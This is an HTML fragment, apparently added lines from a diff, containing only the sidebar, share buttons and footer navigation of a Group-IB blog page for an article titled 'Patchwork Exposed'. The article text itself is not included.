+<a class="competitor-hub-article-sidebar__post" href="https://www.group-ib.com/blog/cybersecurity-predictions-2027/">
+
+<div class="competitor-hub-article-sidebar__post-about">
+<div class="competitor-hub-article-sidebar__post-date k2-caption">December 1</div>
+<div class="competitor-hub-article-sidebar__post-title k2-subtitle2">2027 Cybersecurity Predictions By Dmitry Volkov, CEO of Group-IB</div>
+</div>
+</a>
+<a class="competitor-hub-article-sidebar__post" href="https://www.group-ib.com/blog/telegram-recruitment-campaigns/">
+
+<div class="competitor-hub-article-sidebar__post-about">
+<div class="competitor-hub-article-sidebar__post-date k2-caption">November 26</div>
+<div class="competitor-hub-article-sidebar__post-title k2-subtitle2">Odd Jobs: Inside Telegram Recruitment Campaigns</div>
+</div>
+</a>
+</div>
+<a class="competitor-hub-article-sidebar__more k2-subtitle2" href="/blog/">View more</a>
+</div>
+<div class="competitor-hub-article-sidebar__sticky">
+<div class="competitor-hub-article-sidebar__card competitor-hub-article-sidebar__card--accent">
+<div class="competitor-hub-article-sidebar__card-title k2-title-h5">The latest Cyber Threat Trends and Insights</div>
+<div class="competitor-hub-article-sidebar__card-text k2-body2">Stay ahead with our latest research and insights. Subscribe today.</div>
+<div class="competitor-hub-article-sidebar__form footer-hs-form">
+
+
+</div>
+</div>
+<div class="competitor-hub-article-sidebar__card competitor-hub-article-sidebar__card--share">
+<div class="competitor-hub-article-sidebar__card-title k2-title-h5">Share this article</div>
+<div class="competitor-hub-article-sidebar__card-text k2-body2">Found it interesting?<br/>Don't hesitate to share it to wow your friends or colleagues.</div>
+<div class="competitor-hub-article-sidebar__share new-share-icons">
+<a class="new-share-icons__item" href="https://twitter.com/intent/tweet?text=Patchwork%20Exposed%3A%20Revealing%20the%20Tradecraft%20and%20Operations&amp;url=https%3A%2F%2Fwww.group-ib.com%2Fblog%2Fpatchwork-exposed%2F" rel="noopener" target="_blank"></a>
+<a class="new-share-icons__item" href="https://www.facebook.com/sharer/sharer.php?u=https%3A%2F%2Fwww.group-ib.com%2Fblog%2Fpatchwork-exposed%2F" rel="noopener" target="_blank"></a>
+<a class="new-share-icons__item" href="https://t.me/share/url?url=https%3A%2F%2Fwww.group-ib.com%2Fblog%2Fpatchwork-exposed%2F&amp;text=Patchwork%20Exposed%3A%20Revealing%20the%20Tradecraft%20and%20Operations" rel="noopener" target="_blank"></a>
+<a class="new-share-icons__item" href="https://www.linkedin.com/sharing/share-offsite/?url=https%3A%2F%2Fwww.group-ib.com%2Fblog%2Fpatchwork-exposed%2F" rel="noopener" target="_blank"></a>
+<a class="new-share-icons__item" data-action="share/whatsapp/share" href="https://api.whatsapp.com/send?text=https%3A%2F%2Fwww.group-ib.com%2Fblog%2Fpatchwork-exposed%2F" rel="noopener" target="_blank"></a>
+</div>
+</div>
+</div>
+</div>
+</aside>
+</div>
+</div>
+</div>
+</div>
+</div>
+</div>
+<footer>
+<div>
+<div class="row" style="margin: 0">
+<div class="footer">
+<div class="footer__section-top">
+<div class="footer__logo">
+<a href="/"></a>
+<div class="footer__scrolltotop">
+<a class="scrollto" href="#main-nav"></a>
+</div>
+</div>
+<div class="footer__widget footer__link">
+<div class="footer__wrapper">
+<aside class="widget widget_nav_menu primary_widget" id="nav_menu-3"><div class="widget_title"><h6 class="title-h6">Resources</h6></div><div class="menu-resources-container"><ul class="menu" id="menu-resources"><li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-47020" id="menu-item-47020"><a href="https://www.group-ib.com/resources/research-hub/">Research Hub</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-47021" id="menu-item-47021"><a href="https://www.group-ib.com/resources/knowledge-hub/">Knowledge Hub</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-47022" id="menu-item-47022"><a href="https://www.group-ib.com/resources/webinars/">Webinars</a></li>
+<li class="menu-item menu-item-type-post_type_archive menu-item-object-podcasts menu-item-47023" id="menu-item-47023"><a href="https://www.group-ib.com/resources/podcasts/">Podcasts</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-47024" id="menu-item-47024"><a href="https://www.group-ib.com/top-investigations/">TOP Investigations</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-47025" id="menu-item-47025"><a href="https://www.group-ib.com/resources/ransomware-notes/">Ransomware Notes</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-47026" id="menu-item-47026"><a href="https://www.group-ib.com/ai-hub/">AI Cyberseciruty Hub</a></li>
+</ul></div></aside> </div>
+</div>
+<div class="footer__widget footer__links">
+<aside class="widget widget_nav_menu primary_widget" id="nav_menu-2"><div class="widget_title"><h6 class="title-h6">Products</h6></div><div class="menu-products-container"><ul class="menu" id="menu-products"><li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36285" id="menu-item-36285"><a href="https://www.group-ib.com/products/threat-intelligence/">Threat Intelligence</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36286" id="menu-item-36286"><a href="https://www.group-ib.com/products/fraud-protection/">Fraud Protection</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36287" id="menu-item-36287"><a href="https://www.group-ib.com/products/managed-xdr/">Managed XDR</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36288" id="menu-item-36288"><a href="https://www.group-ib.com/products/attack-surface-management/">Attack Surface Management</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36289" id="menu-item-36289"><a href="https://www.group-ib.com/products/digital-risk-protection/">Digital Risk Protection</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36290" id="menu-item-36290"><a href="https://www.group-ib.com/products/business-email-protection/">Business Email Protection</a></li>
+<li class="mb-32 menu-item menu-item-type-post_type menu-item-object-page menu-item-40866" id="menu-item-40866"><a href="https://www.group-ib.com/products/cyber-fraud-intelligence-platform/">Cyber Fraud Intelligence Platform</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36309" id="menu-item-36309"><a href="https://www.group-ib.com/products/unified-risk-platform/">Unified Risk Platform</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36310" id="menu-item-36310"><a href="https://www.group-ib.com/integrations/">Integrations</a></li>
+</ul></div></aside> </div>
+<div class="footer__widget footer__menu">
+<aside class="widget widget_nav_menu primary_widget" id="nav_menu-5"><div class="widget_title"><h6 class="title-h6">Company</h6></div><div class="menu-company-container"><ul class="menu" id="menu-company"><li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36302" id="menu-item-36302"><a href="https://www.group-ib.com/about-us/">About Group-IB</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36303" id="menu-item-36303"><a href="https://www.group-ib.com/team/">Team</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-service menu-item-36304" id="menu-item-36304"><a href="https://www.group-ib.com/services/cert/">CERT-GIB</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36305" id="menu-item-36305"><a href="https://www.group-ib.com/careers/">Careers</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36306" id="menu-item-36306"><a href="https://www.group-ib.com/careers/internship/">Internship</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-41707" id="menu-item-41707"><a href="https://www.group-ib.com/academic-alliance/">Academic Aliance</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-39769" id="menu-item-39769"><a href="https://www.group-ib.com/sustainability/">Sustainability</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36307" id="menu-item-36307"><a href="https://www.group-ib.com/media-center/">Media Center</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36308" id="menu-item-36308"><a href="https://www.group-ib.com/contacts/">Contact</a></li>
+</ul></div></aside> </div>
+<div class="footer__widget footer__menu">
+<aside class="widget widget_nav_menu primary_widget" id="nav_menu-7"><div class="widget_title"><h6 class="title-h6">Why Group-IB?</h6></div><div class="menu-why-group-ib-container"><ul class="menu" id="menu-why-group-ib"><li class="menu-item menu-item-type-post_type_archive menu-item-object-competitor-hub menu-item-47027" id="menu-item-47027"><a href="https://www.group-ib.com/competitor-hub/">Competitor Hub</a></li>
+<li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-47018" id="menu-item-47018"><a href="/success-stories/">Success Stories</a></li>
+<li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-47019" id="menu-item-47019"><a href="/certificates/">Certificates</a></li>
+</ul></div></aside> </div>
+<div class="footer__widget footer__menu">
+<aside class="widget widget_nav_menu primary_widget" id="nav_menu-6"><div class="widget_title"><h6 class="title-h6">Partners</h6></div><div class="menu-partners-container"><ul class="menu" id="menu-partners"><li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36298" id="menu-item-36298"><a href="https://www.group-ib.com/partner-program/">Partner Program</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36299" id="menu-item-36299"><a href="https://www.group-ib.com/mssp-and-mdr-partner-program/">MSSP and MDR Partner Program</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36300" id="menu-item-36300"><a href="https://www.group-ib.com/technology-partners/">Technology Partners</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-36301" id="menu-item-36301"><a href="https://www.group-ib.com/partners/">Partner Locator</a></li>
+</ul></div></aside> </div>
+</div>
+<div class="footer__section-middle">
+<div class="footer__links-top">
+<a class="footer__widget-title subtitle" href="/services/"> Services<span class="link-arrow link-arrow--color link-arrow--xs-sm"></span> </a>
+</div>
+<div class="footer__links-top">
+<a class="footer__widget-title subtitle" href="/resources/"> Resource Center <span class="link-arrow link-arrow--color link-arrow--xs-sm"></span> </a>
+</div>
+</div>
+<div class="footer__section-subscribe">
+<div class="footer__widget footer__subscribe">
+<div class="footer__widget-title title-h6">Subscribe to stay up to date with the latest cyber threat trends</div>
+<div class="footer__subscribe-form subscribe-form">
+<div class="footer-hs-form">
+<!--[if lte IE 8]>
+                    <script charset="utf-8" type="text/javascript" src="//js.hsforms.net/forms/v2-legacy.js"></script>
+                  <![endif]-->
+
+
+</div>
+</div>
+</div>
+</div>
+<div class="footer__section-contact">
+<div class="footer__widget footer__contacts">
+<div class="footer__widget-title title-h6">Contact</div>
+<div class="footer__contacts-wrapper">
+<div class="footer__contacts-list">
+<ul>
+<li>APAC: <a href="tel:+6531593798">+65 3159 3798</a></li>
+<li>EU &amp; NA: <a href="tel:+31202269090">+31 20 226 90 90</a></li>
+<li>MEA: <a href="tel:+97145681785">+971 4 568 1785</a></li>
+</ul>
+</div>
+<div class="footer__contact-links">
+<a class="footer__email" href="/cdn-cgi/l/email-protection#1970777f76597e6b766c6934707b377a7674"><span class="__cf_email__" data-cfemail="a0c9cec6cfe0c7d2cfd5d08dc9c28ec3cfcd">[email protected]</span></a>
+<div class="footer__socials">
+<ul>
+<li>
+<a href="https://twitter.com/GroupIB" rel="nofollow">
+<div class="footer__socials-icon icon--twitter"></div>
+</a>
+</li>
+<li>
+<a href="https://www.linkedin.com/company/1382013/" rel="nofollow">
+<div class="footer__socials-icon icon--linkedin"></div>
+</a>
+</li>
+<li>
+<a href="https://instagram.com/groupibhq/" rel="nofollow">
+<div class="footer__socials-icon icon--instagram"></div>
+</a>
+</li>
+<li>
+<a href="https://www.facebook.com/groupibHQ" rel="nofollow">
+<div class="footer__socials-icon icon--facebook"></div>
+</a>
+</li>
+<li>
+<a href="https://t.me/Group_IB" rel="nofollow">
+<div class="footer__socials-icon icon--telegram"></div>
+</a>
+</li>
+<li>
+<a href="https://discord.com/invite/QSy3XqjFsh" rel="nofollow">
+<div class="footer__socials-icon icon--discord"></div>
+</a>
+</li>
+</ul>
+</div>
+</div>
+</div>
+</div>
+</div>
+<div class="footer__section-bottom">
+<div class="footer__widget footer__about">
+<div class="footer__copyright">
+<p class="small">© 2003 – 2026 Group-IB is a prediction-first, collective-defense cybersecurity company that unites cyber and fraud to stop attackers before they act.</p>
+</div>
+<div class="footer__bottom-nav">
+<ul>
+<li><a href="/legal/">Legal</a></li>
+<li><a href="/terms-of-use/">Terms of Use</a></li>
+<li><a href="/cookie-policy/">Cookie Policy</a></li>
+<li><a href="/privacy-policy/">Privacy Policy</a></li>
+</ul>
+</div>
+</div>
+</div>
+</div>
+</div>
+</div>
+</footer>
+
+
+
+
+
+
+
+
+
+<!-- Analytics -->
+<!-- Start of HubSpot Embed Code -->
+
+<!-- End of HubSpot Embed Code -->
+<!-- Google Tag Manager: inline loader is in header.php (after consent default). -->
+<!-- Google Tag Manager (noscript) -->
+
+<!-- End Google Tag Manager (noscript) -->
+
+<!-- ZeroBounce HubSpot Validation Widget -->
+
+<!-- 
+
+<div class="container">
+  <a href="https://twitter.com/intent/tweet?text=Patchwork Exposed: Revealing the Tradecraft and Operations&url=https://www.group-ib.com/blog/patchwork-exposed/">Share on Twiter</a>
+  <a href="https://www.facebook.com/sharer/sharer.php?u=https://www.group-ib.com/blog/patchwork-exposed/&quote=Patchwork Exposed: Revealing the Tradecraft and Operations">Share on Facebook</a>
+  <a href="https://t.me/share/url?url=https://www.group-ib.com/blog/patchwork-exposed/&text=Patchwork Exposed: Revealing the Tradecraft and Operations">Share on Telegram</a>
+  <a href="https://www.linkedin.com/sharing/share-offsite/?url=https://www.group-ib.com/blog/patchwork-exposed/">Share on LinkedIn</a>
+  <a href="https://api.whatsapp.com/send?text=https://www.group-ib.com/blog/patchwork-exposed/" data-action="share/whatsapp/share">Share via Whatsapp</a>
+</div>
+
+-->
+<!--Weglot 6.5.1--><aside aria-expanded="false" aria-label="Language selected: English" class="country-selector weglot-dropdown close_outside_click closed weglot-default wg-" data-wg-notranslate="" tabindex="0"><ul role="none"></ul></aside> </body>
+</html>
